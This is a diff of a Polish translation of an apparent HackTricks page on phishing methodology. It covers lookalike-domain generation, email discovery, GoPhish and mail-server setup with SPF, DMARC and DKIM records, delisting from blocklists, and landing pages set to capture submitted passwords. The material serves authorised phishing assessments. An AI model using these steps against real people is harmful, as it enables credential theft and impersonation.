@@ -1,104 +1,104 @@
-# Metodologia phishingu
+# <span class="translation-source-anchor" id="phishing-methodology"></span>Metodyka phishingu
 
 {{#include ../../banners/hacktricks-training.md}}
 
-## Metodologia
+## <span class="translation-source-anchor" id="methodology"></span>Metodyka
 
-1. Rozpoznaj ofiarę
+1. Rozpoznanie ofiary
    1. Wybierz **domenę ofiary**.
-   2. Przeprowadź podstawowe rozpoznanie sieci, **wyszukując portale logowania** używane przez ofiarę, i **zdecyduj**, który z nich będziesz **imitować**.
-   3. Użyj **OSINT**, aby **znaleźć adresy e-mail**.
+   2. Przeprowadź podstawowe rozpoznanie witryny, **wyszukując portale logowania** używane przez ofiarę, i **zdecyduj** , który z nich będziesz **podszywać się pod**.
+   3. Wykorzystaj **OSINT** , aby **znaleźć adresy e-mail**.
 2. Przygotuj środowisko
-   1. **Kup domenę**, której użyjesz do oceny phishingowej.
-   2. **Skonfiguruj rekordy związane z usługą poczty e-mail** (SPF, DMARC, DKIM, rDNS).
-   3. Skonfiguruj VPS z **gophish**.
+   1. **Kup domenę** , której użyjesz do przeprowadzenia oceny podatności na phishing
+   2. **Skonfiguruj rekordy** związane z usługą poczty e-mail (SPF, DMARC, DKIM, rDNS)
+   3. Skonfiguruj VPS z **gophish**
 3. Przygotuj kampanię
-   1. Przygotuj **szablon wiadomości e-mail**.
-   2. Przygotuj **stronę internetową** do kradzieży danych uwierzytelniających.
+   1. Przygotuj **szablon wiadomości e-mail**
+   2. Przygotuj **stronę internetową** do kradzieży danych logowania
 4. Uruchom kampanię!
 
-## Generowanie podobnych nazw domen lub zakup zaufanej domeny
+## <span class="translation-source-anchor" id="generate-similar-domain-names-or-buy-a-trusted-domain"></span>Wygeneruj podobne nazwy domen lub kup domenę cieszącą się zaufaniem
 
-### Techniki modyfikowania nazw domen
+### <span class="translation-source-anchor" id="domain-name-variation-techniques"></span>Techniki modyfikowania nazw domen
 
-- **Słowo kluczowe**: Nazwa domeny **zawiera** ważne **słowo kluczowe** z oryginalnej domeny (np. zelster.com-management.com).<sup>[[1]](#references)</sup>
-- **Subdomena z łącznikiem**: Zastąp **kropkę łącznikiem** w subdomenie (np. www-zelster.com).
-- **Nowa TLD**: Ta sama domena z użyciem **nowej TLD** (np. zelster.org).
-- **Homoglif**: **Zastępuje** literę w nazwie domeny **podobnie wyglądającą literą** (np. zelfser.com).
+- **Słowo kluczowe**: nazwa domeny **zawiera** ważne **słowo kluczowe** z oryginalnej domeny (np. zelster.com-management.com).<sup>[[1]](#references)</sup>
+- **Subdomena z łącznikiem**: zamień **kropkę na łącznik** w subdomenie (np. www-zelster.com).
+- **Nowa domena najwyższego poziomu**: ta sama domena z **nową domeną najwyższego poziomu** (np. zelster.org)
+- **Homoglif**: **zastępuje** literę w nazwie domeny **podobnie wyglądającą literą** (np. zelfser.com).
 
 
 {{#ref}}
 homograph-attacks.md
 {{#endref}}
-- **Przestawienie:** **Zamienia miejscami dwie litery** w nazwie domeny (np. zelsetr.com).
-- **Liczba pojedyncza/mnoga**: Dodaje lub usuwa „s” na końcu nazwy domeny (np. zeltsers.com).
-- **Pominięcie**: **Usuwa jedną** z liter nazwy domeny (np. zelser.com).
-- **Powtórzenie:** **Powtarza jedną** z liter nazwy domeny (np. zeltsser.com).
-- **Zastąpienie**: Podobne do homoglifów, ale mniej dyskretne. Zastępuje jedną z liter w nazwie domeny, na przykład literą znajdującą się blisko oryginalnej na klawiaturze (np. zektser.com).
-- **Dodanie subdomeny**: Wstawia **kropkę** wewnątrz nazwy domeny (np. ze.lster.com).
+- **Przestawienie:** **zamienia miejscami dwie litery** w nazwie domeny (np. zelsetr.com).
+- **Utworzenie liczby pojedynczej/mnogiej**: dodaje lub usuwa „s” na końcu nazwy domeny (np. zeltsers.com).
+- **Pominięcie**: **usuwa jedną** z liter w nazwie domeny (np. zelser.com).
+- **Powtórzenie:** **powtarza jedną** z liter w nazwie domeny (np. zeltsser.com).
+- **Podmiana**: Podobnie jak homoglify, ale mniej ukryta. Zastępuje jedną z liter w nazwie domeny, być może literą znajdującą się na klawiaturze blisko oryginalnej (np. zektser.com).
+- **Podział domeny**: Wstawia **kropkę** wewnątrz nazwy domeny (np. ze.lster.com).
 - **Wstawienie**: **Wstawia literę** do nazwy domeny (np. zerltser.com).
-- **Brak kropki**: Dołącza TLD do nazwy domeny (np. zelstercom.com).
+- **Brak kropki**: Dodaje TLD do nazwy domeny (np. zelstercom.com).
 
 **Narzędzia automatyczne**
 
 - [**dnstwist**](https://github.com/elceef/dnstwist)
 - [**urlcrazy**](https://github.com/urbanadventurer/urlcrazy)
 
-**Strony internetowe**
+**Witryny**
 
 - [https://dnstwist.it/](https://dnstwist.it)
 - [https://dnstwister.report/](https://dnstwister.report)
 - [https://www.internetmarketingninjas.com/tools/free-tools/domain-typo-generator/](https://www.internetmarketingninjas.com/tools/free-tools/domain-typo-generator/)
 
-### Bitflipping
+### <span class="translation-source-anchor" id="bitflipping"></span>Odwracanie bitów
 
-Istnieje **możliwość, że niektóre przechowywane lub przesyłane bity zostaną automatycznie odwrócone** z różnych przyczyn, takich jak rozbłyski słoneczne, promieniowanie kosmiczne lub błędy sprzętowe.
+Istnieje **możliwość automatycznego odwrócenia niektórych przechowywanych lub przesyłanych bitów** wskutek różnych czynników, takich jak rozbłyski słoneczne, promieniowanie kosmiczne lub błędy sprzętowe.
 
-Gdy tę koncepcję **zastosuje się do żądań DNS**, może się zdarzyć, że **domena otrzymana przez serwer DNS** będzie inna niż domena pierwotnie zażądana.
+Gdy tę koncepcję **zastosuje się do żądań DNS**, możliwe jest, że **domena otrzymana przez serwer DNS** będzie inna niż domena pierwotnie żądana.
 
 Na przykład zmiana pojedynczego bitu w domenie „windows.com” może zmienić ją na „windnws.com”.
 
-Atakujący mogą **wykorzystać to, rejestrując wiele domen powstałych przez bitflipping**, podobnych do domeny ofiary. Ich celem jest przekierowanie legalnych użytkowników do własnej infrastruktury.
+Atakujący mogą **wykorzystać to, rejestrując wiele domen powstałych w wyniku odwrócenia bitów** , podobnych do domeny ofiary. Ich celem jest przekierowanie legalnych użytkowników do własnej infrastruktury.
 
-Więcej informacji znajdziesz tutaj: [https://www.bleepingcomputer.com/news/security/hijacking-traffic-to-microsoft-s-windowscom-with-bitflipping/](https://www.bleepingcomputer.com/news/security/hijacking-traffic-to-microsoft-s-windowscom-with-bitflipping/).<sup>[[10]](#references)[[11]](#references)</sup>
+Więcej informacji: [https://www.bleepingcomputer.com/news/security/hijacking-traffic-to-microsoft-s-windowscom-with-bitflipping/](https://www.bleepingcomputer.com/news/security/hijacking-traffic-to-microsoft-s-windowscom-with-bitflipping/).<sup>[[10]](#references)[[11]](#references)</sup>
 
-### Kup zaufaną domenę
+### <span class="translation-source-anchor" id="buy-a-trusted-domain"></span>Kup zaufaną domenę
 
-Na stronie [https://www.expireddomains.net/](https://www.expireddomains.net) możesz wyszukać wygasłą domenę, której można użyć.\
-Aby upewnić się, że wygasła domena, którą zamierzasz kupić, **ma już dobrą pozycję SEO**, możesz sprawdzić, jak jest sklasyfikowana w:
+Możesz wyszukać na [https://www.expireddomains.net/](https://www.expireddomains.net) wygasłą domenę, której możesz użyć.\
+Aby upewnić się, że wygasła domena, którą zamierzasz kupić, **ma już dobrą pozycję w SEO** , możesz sprawdzić, jak jest sklasyfikowana w:
 
 - [http://www.fortiguard.com/webfilter](http://www.fortiguard.com/webfilter)
 - [https://urlfiltering.paloaltonetworks.com/query/](https://urlfiltering.paloaltonetworks.com/query/)
 
-## Wyszukiwanie adresów e-mail
+## <span class="translation-source-anchor" id="discovering-emails"></span>Odkrywanie adresów e-mail
 
-- [https://github.com/laramies/theHarvester](https://github.com/laramies/theHarvester) (100% za darmo)
-- [https://phonebook.cz/](https://phonebook.cz) (100% za darmo)
+- [https://github.com/laramies/theHarvester](https://github.com/laramies/theHarvester) (w 100% bezpłatne)
+- [https://phonebook.cz/](https://phonebook.cz) (w 100% bezpłatne)
 - [https://maildb.io/](https://maildb.io)
 - [https://hunter.io/](https://hunter.io)
 - [https://anymailfinder.com/](https://anymailfinder.com)
 
-Aby **znaleźć więcej** prawidłowych adresów e-mail lub **zweryfikować te**, które udało Ci się już znaleźć, sprawdź, czy możesz przeprowadzić brute force na serwerach SMTP ofiary. [Dowiedz się tutaj, jak weryfikować/wyszukiwać adresy e-mail](../../network-services-pentesting/pentesting-smtp/index.html#username-bruteforce-enumeration).\
-Ponadto pamiętaj, że jeśli użytkownicy korzystają z **portalu internetowego, aby uzyskać dostęp do poczty**, możesz sprawdzić, czy jest podatny na **brute force nazw użytkowników**, i wykorzystać tę podatność, jeśli to możliwe.
+Aby **odkryć więcej** prawidłowych adresów e-mail lub **zweryfikować te** , które już udało Ci się odkryć, możesz sprawdzić, czy da się przeprowadzić atak brute force na serwery SMTP ofiary. [Dowiedz się tutaj, jak weryfikować/odkrywać adresy e-mail](../../network-services-pentesting/pentesting-smtp/index.html#username-bruteforce-enumeration).\
+Ponadto pamiętaj, że jeśli użytkownicy korzystają z **jakiegoś portalu internetowego, aby uzyskać dostęp do poczty**, możesz sprawdzić, czy jest on podatny na **atak brute force na nazwy użytkowników**, a jeśli to możliwe, wykorzystać tę lukę.
 
-## Konfiguracja GoPhish
+## <span class="translation-source-anchor" id="configuring-gophish"></span>Konfigurowanie GoPhish
 
-### Instalacja
+### <span class="translation-source-anchor" id="installation"></span>Instalacja
 
-Możesz pobrać GoPhish ze strony [https://github.com/gophish/gophish/releases/tag/v0.11.0](https://github.com/gophish/gophish/releases/tag/v0.11.0)
+Możesz pobrać go z [https://github.com/gophish/gophish/releases/tag/v0.11.0](https://github.com/gophish/gophish/releases/tag/v0.11.0)
 
-Pobierz go, rozpakuj w katalogu `/opt/gophish` i uruchom `/opt/gophish/gophish`\
-W danych wyjściowych pojawi się hasło użytkownika admin dla portu 3333. Otwórz ten port i użyj tych danych uwierzytelniających, aby zmienić hasło administratora. Może być konieczne przekierowanie tego portu lokalnie:
+Pobierz i rozpakuj go w katalogu `/opt/gophish`, a następnie uruchom `/opt/gophish/gophish`\
+W danych wyjściowych pojawi się hasło użytkownika admin na porcie 3333. Otwórz więc ten port i użyj tych danych logowania, aby zmienić hasło administratora. Może być konieczne przekierowanie tego portu do komputera lokalnego:
 
 ```bash
 ssh -L 3333:127.0.0.1:3333 <user>@<ip>
 ```
 
-### Konfiguracja
+### <span class="translation-source-anchor" id="configuration"></span>Konfiguracja
 
 **Konfiguracja certyfikatu TLS**
 
-Przed tym krokiem musisz **już kupić domenę**, której zamierzasz użyć, i musi ona **wskazywać** na **adres IP VPS-a**, na którym konfigurujesz **gophish**.
+Przed tym krokiem należy **mieć już kupioną domenę** , której zamierzasz używać, i musi ona **wskazywać** na **adres IP VPS-a** , na którym konfigurujesz **gophish**.
 
 ```bash
 DOMAIN="<domain>"
@@ -122,20 +122,20 @@ Rozpocznij instalację: `apt-get install postfix`
 
 Następnie dodaj domenę do następujących plików:
 
-- **/etc/postfix/virtual_domains**
-- **/etc/postfix/transport**
-- **/etc/postfix/virtual_regexp**
+- `/etc/postfix/virtual_domains`
+- `/etc/postfix/transport`
+- `/etc/postfix/virtual_regexp`
 
-**Zmień również wartości następujących zmiennych w pliku /etc/postfix/main.cf**
+Zmień też te zmienne w pliku `/etc/postfix/main.cf`:
 
 `myhostname = <domain>`\
 `mydestination = $myhostname, <domain>, localhost.com, localhost`
 
-Na koniec zmień zawartość plików **`/etc/hostname`** i **`/etc/mailname`**, wpisując nazwę swojej domeny, a następnie **uruchom ponownie VPS.**
+Na koniec zmodyfikuj pliki **`/etc/hostname`** i **`/etc/mailname`** , wpisując nazwę swojej domeny, a następnie **uruchom ponownie VPS-a.**
 
-Teraz utwórz rekord **DNS A** dla `mail.<domain>`, wskazujący na **adres IP** VPS, oraz rekord **DNS MX** wskazujący na `mail.<domain>`.
+Teraz utwórz **rekord DNS A** dla `mail.<domain>`, wskazujący na **adres IP** VPS-a, oraz rekord **DNS MX** wskazujący na `mail.<domain>`
 
-Teraz przetestujmy wysyłanie wiadomości e-mail:
+Teraz sprawdźmy, czy można wysłać wiadomość e-mail:
 
 ```bash
 apt install mailutils
@@ -145,7 +145,7 @@ echo "This is the body of the email" | mail -s "This is the subject line" test@e
 **Konfiguracja Gophish**
 
 Zatrzymaj działanie gophish i skonfigurujmy go.\
-Zmień `/opt/gophish/config.json` na następującą zawartość (zwróć uwagę na użycie https):
+Zmień plik `/opt/gophish/config.json` zgodnie z poniższym przykładem (zwróć uwagę na użycie https):
 
 ```bash
 {
@@ -223,7 +223,7 @@ case $1 in
 esac
 ```
 
-Dokończ konfigurację usługi i sprawdź ją, wykonując następujące czynności:
+Dokończ konfigurację usługi i sprawdź jej działanie, wykonując:
 
 ```bash
 mkdir /var/log/gophish
@@ -236,43 +236,43 @@ ss -l | grep "3333\|443"
 service gophish stop
 ```
 
-## Konfiguracja serwera pocztowego i domeny
+## <span class="translation-source-anchor" id="configuring-mail-server-and-domain"></span>Konfiguracja serwera pocztowego i domeny
 
-### Poczekaj i działaj legalnie
+### <span class="translation-source-anchor" id="wait--be-legit"></span>Poczekaj i działaj zgodnie z prawem
 
-Im starsza domena, tym mniejsze prawdopodobieństwo, że zostanie uznana za spam. Dlatego przed oceną phishingową należy odczekać jak najdłużej (co najmniej 1 tydzień). Ponadto, jeśli umieścisz na stronie treści z sektora cieszącego się dobrą reputacją, reputacja domeny będzie lepsza.
+Im starsza domena, tym mniejsze prawdopodobieństwo, że zostanie uznana za spam. Dlatego przed oceną podatności na phishing należy odczekać jak najdłużej (co najmniej 1 tydzień). Co więcej, jeśli umieścisz na niej stronę z branży cieszącej się dobrą reputacją, reputacja domeny będzie lepsza.
 
-Pamiętaj, że nawet jeśli musisz odczekać tydzień, możesz już teraz zakończyć konfigurację.
+Pamiętaj, że nawet jeśli musisz poczekać tydzień, możesz już teraz dokończyć konfigurację.
 
-### Konfiguracja rekordu Reverse DNS (rDNS)
+### <span class="translation-source-anchor" id="configure-reverse-dns-rdns-record"></span>Konfiguracja rekordu odwrotnego DNS (rDNS)
 
-Ustaw rekord rDNS (PTR), który wskazuje adres IP VPS na nazwę domeny.
+Ustaw rekord rDNS (PTR), który będzie rozwiązywał adres IP VPS-a na nazwę domeny.
 
-### Rekord Sender Policy Framework (SPF)
+### <span class="translation-source-anchor" id="sender-policy-framework-spf-record"></span>Rekord Sender Policy Framework (SPF)
 
 Musisz **skonfigurować rekord SPF dla nowej domeny**. Jeśli nie wiesz, czym jest rekord SPF, [**przeczytaj tę stronę**](../../network-services-pentesting/pentesting-smtp/index.html#spf).
 
-Możesz skorzystać z [https://www.spfwizard.net/](https://www.spfwizard.net), aby wygenerować politykę SPF (użyj adresu IP VPS).
+Możesz użyć [https://www.spfwizard.net/](https://www.spfwizard.net), aby wygenerować swoją politykę SPF (użyj adresu IP maszyny VPS).
 
-![Formularz SPF Wizard do generowania rekordu SPF dla domeny phishingowej](<../../images/image (1037).png>)
+![Formularz kreatora SPF do generowania rekordu SPF dla domeny phishingowej](<../../images/image (1037).png>)
 
-To jest treść, którą należy ustawić w rekordzie TXT w domenie:
+Oto zawartość, którą należy umieścić w rekordzie TXT domeny:
 
 ```bash
 v=spf1 mx a ip4:ip.ip.ip.ip ?all
 ```
 
-### Rekord Domain-based Message Authentication, Reporting & Conformance (DMARC)
+### <span class="translation-source-anchor" id="domain-based-message-authentication-reporting--conformance-dmarc-record"></span>Rekord DMARC (Domain-based Message Authentication, Reporting & Conformance)
 
 Musisz **skonfigurować rekord DMARC dla nowej domeny**. Jeśli nie wiesz, czym jest rekord DMARC, [**przeczytaj tę stronę**](../../network-services-pentesting/pentesting-smtp/index.html#dmarc).
 
-Musisz utworzyć nowy rekord DNS TXT wskazujący na nazwę hosta `_dmarc.<domain>` i zawierający następującą treść:
+Musisz utworzyć nowy rekord DNS TXT dla nazwy hosta `_dmarc.<domain>`, zawierający następującą treść:
 
 ```bash
 v=DMARC1; p=none
 ```
 
-### DomainKeys Identified Mail (DKIM)
+### <span class="translation-source-anchor" id="domainkeys-identified-mail-dkim"></span>Poczta identyfikowana kluczami domenowymi (DKIM)
 
 Musisz **skonfigurować DKIM dla nowej domeny**. Jeśli nie wiesz, czym jest rekord DKIM, [**przeczytaj tę stronę**](../../network-services-pentesting/pentesting-smtp/index.html#dkim).
 
@@ -285,17 +285,17 @@ Ten samouczek bazuje na: [https://www.digitalocean.com/community/tutorials/how-t
 > v=DKIM1; h=sha256; k=rsa; p=MIIBIjANBgkqhkiG9w0BAQEFAAOCAQ8AMIIBCgKCAQEA0wPibdqPtzYk81njjQCrChIcHzxOp8a1wjbsoNtka2X9QXCZs+iXkvw++QsWDtdYu3q0Ofnr0Yd/TmG/Y2bBGoEgeE+YTUG2aEgw8Xx42NLJq2D1pB2lRQPW4IxefROnXu5HfKSm7dyzML1gZ1U0pR5X4IZCH0wOPhIq326QjxJZm79E1nTh3xj" "Y9N/Dt3+fVnIbMupzXE216TdFuifKM6Tl6O/axNsbswMS1TH812euno8xRpsdXJzFlB9q3VbMkVWig4P538mHolGzudEBg563vv66U8D7uuzGYxYT4WS8NVm3QBMg0QKPWZaKp+bADLkOSB9J2nUpk4Aj9KB5swIDAQAB
 > ```
 
-### Sprawdź ocenę konfiguracji poczty e-mail
+### <span class="translation-source-anchor" id="test-your-email-configuration-score"></span>Sprawdź ocenę konfiguracji poczty e-mail
 
 Możesz to zrobić za pomocą [https://www.mail-tester.com/](https://www.mail-tester.com)\
-Otwórz stronę i wyślij wiadomość e-mail na podany adres:
+Wystarczy otworzyć stronę i wysłać wiadomość e-mail na podany tam adres:
 
 ```bash
 echo "This is the body of the email" | mail -s "This is the subject line" test-iimosa79z@srv1.mail-tester.com
 ```
 
-Możesz też **sprawdzić konfigurację poczty e-mail**, wysyłając wiadomość na adres `check-auth@verifier.port25.com` i **odczytując odpowiedź** (w tym celu musisz **otworzyć** port **25** i sprawdzić odpowiedź w pliku _/var/mail/root_, jeśli wyślesz wiadomość jako root).\
-Sprawdź, czy przechodzisz wszystkie testy:
+Możesz również **sprawdzić konfigurację poczty e-mail** , wysyłając wiadomość na adres `check-auth@verifier.port25.com` i **odczytując odpowiedź** (w tym celu musisz **otworzyć** port **25** i sprawdzić odpowiedź w pliku _/var/mail/root_ jeśli wysyłasz wiadomość jako root).\
+Sprawdź, czy wszystkie testy zakończyły się pomyślnie:
 
 ```bash
 ==========================================================
@@ -308,7 +308,7 @@ Sender-ID check:    pass
 SpamAssassin check: ham
 ```
 
-Możesz też wysłać **wiadomość na kontrolowane przez siebie konto Gmail** i sprawdzić **nagłówki wiadomości** w skrzynce odbiorczej Gmaila. W polu nagłówka `Authentication-Results` powinno być `dkim=pass`.
+Możesz też wysłać **wiadomość na kontrolowane przez siebie konto Gmail** i sprawdzić **nagłówki wiadomości e-mail** w skrzynce odbiorczej Gmaila. W polu nagłówka `Authentication-Results` powinna być obecna wartość `dkim=pass`.
 
 ```
 Authentication-Results: mx.google.com;
@@ -316,34 +316,34 @@ Authentication-Results: mx.google.com;
        dkim=pass header.i=@example.com;
 ```
 
-### Usuwanie z czarnej listy Spamhouse
+### <span class="translation-source-anchor" id="removing-from-spamhouse-blacklist"></span>​Usuwanie z czarnej listy Spamhouse
 
-Strona [www.mail-tester.com](https://www.mail-tester.com) może wskazać, czy Twoja domena jest blokowana przez spamhouse. Możesz poprosić o usunięcie swojej domeny/IP pod adresem: ​[https://www.spamhaus.org/lookup/](https://www.spamhaus.org/lookup/)
+Strona [www.mail-tester.com](https://www.mail-tester.com) może wskazać, czy Twoja domena jest blokowana przez Spamhouse. Możesz poprosić o usunięcie domeny/adresu IP pod adresem: ​[https://www.spamhaus.org/lookup/](https://www.spamhaus.org/lookup/)
 
-### Usuwanie z czarnej listy Microsoft
+### <span class="translation-source-anchor" id="removing-from-microsoft-blacklist"></span>Usuwanie z czarnej listy Microsoftu
 
-​​Możesz poprosić o usunięcie swojej domeny/IP pod adresem [https://sender.office.com/](https://sender.office.com).
+​​Możesz poprosić o usunięcie domeny/adresu IP pod adresem [https://sender.office.com/](https://sender.office.com).
 
-## Tworzenie i uruchamianie kampanii GoPhish
+## <span class="translation-source-anchor" id="create--launch-gophish-campaign"></span>Tworzenie i uruchamianie kampanii GoPhish
 
-### Profil wysyłkowy
+### <span class="translation-source-anchor" id="sending-profile"></span>Profil wysyłkowy
 
 - Ustaw **nazwę identyfikującą** profil nadawcy
-- Zdecyduj, z którego konta będziesz wysyłać phishingowe wiadomości e-mail. Sugestie: _noreply, support, servicedesk, salesforce..._
+- Zdecyduj, z którego konta będziesz wysyłać wiadomości phishingowe. Propozycje: _noreply, support, servicedesk, salesforce..._
 - Możesz pozostawić pola nazwy użytkownika i hasła puste, ale pamiętaj, aby zaznaczyć opcję Ignore Certificate Errors
 
-![Tworzenie i uruchamianie kampanii GoPhish - Profil wysyłkowy: Możesz pozostawić pola nazwy użytkownika i hasła puste, ale pamiętaj, aby zaznaczyć opcję Ignore Certificate Errors](<../../images/image (253) (1) (2) (1) (1) (2) (2) (3) (3) (5) (3) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (10) (15) (2).png>)
+![Utwórz i uruchom kampanię GoPhish — profil wysyłania: Możesz pozostawić pola nazwy użytkownika i hasła puste, ale pamiętaj, aby zaznaczyć opcję Ignore Certificate Errors](<../../images/image (253) (1) (2) (1) (1) (2) (2) (3) (3) (5) (3) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (10) (15) (2).png>)
 
 > [!TIP]
-> Zaleca się skorzystanie z funkcji "**Send Test Email**", aby sprawdzić, czy wszystko działa.\
-> Zalecam **wysyłanie testowych wiadomości e-mail na adresy 10min mails**, aby uniknąć trafienia na czarną listę podczas testów.
+> Zaleca się użycie funkcji „**Wyślij testowy e-mail**”, aby sprawdzić, czy wszystko działa.\
+> Zalecałbym **wysyłanie testowych e-maili na adresy 10min mail** , aby uniknąć trafienia na czarną listę podczas testów.
 
-### Szablon wiadomości e-mail
+### <span class="translation-source-anchor" id="email-template"></span>Szablon e-maila
 
-- Ustaw **nazwę identyfikującą** szablon
-- Następnie wpisz **temat** (nic dziwnego, po prostu coś, czego można się spodziewać w zwykłej wiadomości e-mail)
-- Upewnij się, że zaznaczono opcję "**Add Tracking Image**"
-- Napisz **szablon wiadomości e-mail** (możesz użyć zmiennych, tak jak w poniższym przykładzie):
+- Ustaw **nazwę, która pozwoli zidentyfikować** szablon
+- Następnie wpisz **temat** (niczego dziwnego, po prostu coś, czego można się spodziewać w zwykłym e-mailu)
+- Upewnij się, że zaznaczono opcję „**Dodaj obraz śledzący**”
+- Napisz **szablon e-maila** (możesz użyć zmiennych, jak w poniższym przykładzie):
 
 ```html
 <html>
@@ -364,63 +364,63 @@ WRITE HERE SOME SIGNATURE OF SOMEONE FROM THE COMPANY
 </html>
 ```
 
-Pamiętaj, że **aby zwiększyć wiarygodność wiadomości e-mail**, zaleca się użycie podpisu z wiadomości od klienta. Oto kilka sugestii:
+Pamiętaj, że **aby zwiększyć wiarygodność e-maila**, zaleca się użycie podpisu z wiadomości e-mail od klienta. Oto kilka propozycji:
 
-- Wyślij wiadomość e-mail na **nieistniejący adres** i sprawdź, czy odpowiedź zawiera podpis.
-- Wyszukaj **publiczne adresy e-mail**, takie jak info@ex.com, press@ex.com lub public@ex.com, wyślij na nie wiadomość i poczekaj na odpowiedź.
-- Spróbuj skontaktować się z **odkrytym, prawidłowym adresem e-mail** i poczekaj na odpowiedź.
+- Wyślij e-mail na **nieistniejący adres** i sprawdź, czy odpowiedź zawiera podpis.
+- Wyszukaj **publiczne adresy e-mail** , takie jak info@ex.com, press@ex.com lub public@ex.com, wyślij na nie wiadomość i poczekaj na odpowiedź.
+- Spróbuj skontaktować się z **którymś ze znalezionych, prawidłowych adresów e-mail** i poczekaj na odpowiedź
 
-![Sending Profile - Email Template: Spróbuj skontaktować się z odkrytym, prawidłowym adresem e-mail i poczekaj na odpowiedź](<../../images/image (80).png>)
+![Profil wysyłania — szablon e-maila: Spróbuj skontaktować się z którymś ze znalezionych, prawidłowych adresów e-mail i poczekaj na odpowiedź](<../../images/image (80).png>)
 
 > [!TIP]
-> Email Template umożliwia również **załączanie plików do wysłania**. Jeśli chcesz też przechwytywać wyzwania NTLM za pomocą specjalnie spreparowanych plików/dokumentów, [przeczytaj tę stronę](../../windows-hardening/ntlm/places-to-steal-ntlm-creds.md).
+> Szablon e-maila umożliwia również **dołączanie plików do wysyłki**. Jeśli chcesz także przechwytywać wyzwania NTLM za pomocą specjalnie spreparowanych plików lub dokumentów, [przeczytaj tę stronę](../../windows-hardening/ntlm/places-to-steal-ntlm-creds.md).
 
-### Strona docelowa
+### <span class="translation-source-anchor" id="landing-page"></span>Strona docelowa
 
 - Wpisz **nazwę**
 - **Wpisz kod HTML** strony internetowej. Pamiętaj, że możesz **zaimportować** strony internetowe.
-- Zaznacz **Capture Submitted Data** i **Capture Passwords**
+- Zaznacz opcje **Przechwytuj przesłane dane** i **Przechwytuj hasła**
 - Ustaw **przekierowanie**
 
-![Email Template - Landing Page: Zaznacz Capture Submitted Data i Capture Passwords](<../../images/image (826).png>)
+![Szablon e-maila — strona docelowa: Zaznacz opcje Przechwytuj przesłane dane i Przechwytuj hasła](<../../images/image (826).png>)
 
 > [!TIP]
-> Zwykle trzeba będzie zmodyfikować kod HTML strony i przetestować ją lokalnie (na przykład przy użyciu serwera Apache), **aż uzyskasz oczekiwany rezultat.** Następnie wklej ten kod HTML w polu.\
-> Jeśli potrzebujesz **użyć zasobów statycznych** dla strony HTML (na przykład plików CSS i JS), możesz zapisać je w _**/opt/gophish/static/endpoint**_, a następnie uzyskać do nich dostęp pod adresem _**/static/\<filename>**_
+> Zazwyczaj trzeba zmodyfikować kod HTML strony i przetestować ją lokalnie (na przykład z użyciem serwera Apache), **aż uzyskasz zadowalający efekt.** Następnie wklej ten kod HTML w polu.\
+> Pamiętaj, że jeśli chcesz **użyć zasobów statycznych** w kodzie HTML (na przykład plików CSS i JS), możesz zapisać je w katalogu _**/opt/gophish/static/endpoint**_ a następnie uzyskać do nich dostęp pod adresem _**/static/\<filename>**_
 
 > [!TIP]
-> Jako przekierowanie możesz ustawić **przekierowanie użytkowników na główną, prawdziwą stronę internetową ofiary** albo na przykład przekierować ich do _/static/migration.html_, wyświetlić **obracające się kółko (**[**https://loading.io/**](https://loading.io)**) przez 5 sekund, a następnie poinformować, że proces zakończył się pomyślnie**.
+> W przypadku przekierowania możesz **przekierować użytkowników na legalną stronę główną** ofiary lub na przykład na stronę _/static/migration.html_ , wyświetlić **animację ładowania (**[**https://loading.io/**](https://loading.io)**) przez 5 sekund, a następnie poinformować, że proces zakończył się powodzeniem**.
 
-### Użytkownicy i grupy
+### <span class="translation-source-anchor" id="users--groups"></span>Użytkownicy i grupy
 
 - Ustaw nazwę
-- **Zaimportuj dane** (pamiętaj, że aby użyć szablonu z przykładu, potrzebujesz imienia, nazwiska i adresu e-mail każdego użytkownika)
+- **Zaimportuj dane** (pamiętaj, że aby skorzystać z szablonu w tym przykładzie, potrzebujesz imienia, nazwiska i adresu e-mail każdego użytkownika)
 
-![Landing Page - Users & Groups: Zaimportuj dane (pamiętaj, że aby użyć szablonu z przykładu, potrzebujesz imienia, nazwiska i adresu e-mail każdego użytkownika)](<../../images/image (163).png>)
+![Strona docelowa — Użytkownicy i grupy: Zaimportuj dane (pamiętaj, że aby skorzystać z szablonu w tym przykładzie, potrzebujesz imienia, nazwiska i adresu e-mail każdego użytkownika)](<../../images/image (163).png>)
 
-### Kampania
+### <span class="translation-source-anchor" id="campaign"></span>Kampania
 
-Na koniec utwórz kampanię, wybierając nazwę, szablon wiadomości e-mail, stronę docelową, URL, profil wysyłkowy i grupę. Pamiętaj, że URL będzie linkiem wysłanym do ofiar.
+Na koniec utwórz kampanię, wybierając nazwę, szablon wiadomości e-mail, stronę docelową, adres URL, profil wysyłki i grupę. Pamiętaj, że adres URL będzie linkiem wysyłanym ofiarom.
 
-Pamiętaj, że **Sending Profile umożliwia wysłanie testowej wiadomości e-mail, aby sprawdzić, jak będzie wyglądać końcowa wiadomość phishingowa**:
+Pamiętaj, że **profil wysyłki umożliwia wysłanie testowej wiadomości e-mail, aby sprawdzić, jak będzie wyglądać końcowa wiadomość phishingowa**:
 
-![Users & Groups - Campaign: Pamiętaj, że Sending Profile umożliwia wysłanie testowej wiadomości e-mail, aby sprawdzić, jak będzie wyglądać końcowa wiadomość phishingowa](<../../images/image (192).png>)
+![Użytkownicy i grupy — Kampania: Pamiętaj, że profil wysyłki umożliwia wysłanie testowej wiadomości e-mail, aby sprawdzić, jak będzie wyglądać końcowa wiadomość phishingowa](<../../images/image (192).png>)
 
-Gdy wszystko będzie gotowe, uruchom kampanię!
+Gdy wszystko będzie gotowe, po prostu uruchom kampanię!
 
-## Klonowanie stron internetowych
+## <span class="translation-source-anchor" id="website-cloning"></span>Klonowanie witryny
 
-Jeśli z jakiegoś powodu chcesz sklonować stronę internetową, sprawdź tę stronę:
+Jeśli z jakiegoś powodu chcesz sklonować witrynę, odwiedź następującą stronę:
 
 
 {{#ref}}
 clone-a-website.md
 {{#endref}}
 
-## Dokumenty i pliki z backdoorem
+## <span class="translation-source-anchor" id="backdoored-documents--files"></span>Dokumenty i pliki z backdoorem
 
